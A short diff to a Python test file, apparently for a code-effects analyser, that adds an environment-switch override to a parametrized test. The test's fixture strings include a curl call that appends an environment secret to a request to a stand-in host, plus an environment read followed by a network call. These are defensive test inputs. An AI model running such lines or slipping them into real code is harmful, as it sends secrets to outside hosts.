@@ -92,7 +92,8 @@ def test_a_program_with_no_effects_is_covered_with_nothing_to_judge():
     "import os, subprocess\nsubprocess.run(['curl', 'https://x.invalid/?k=' + os.getenv('K')])",
     "import os, requests\nk = os.environ['K']\nrequests.get('https://x.invalid/a')",   # env read + network
 ])
-def test_anything_not_provable_stays_uncovered(code):
+def test_anything_not_provable_stays_uncovered(code, monkeypatch):
+    monkeypatch.setenv("KAVACH_READER_PYTHON", "off")      # final config (owner 5 Dec, docs/final-config.md): the reader-python switches are on by default; this is the reading without them
     assert lines(code) is None, code
 
 
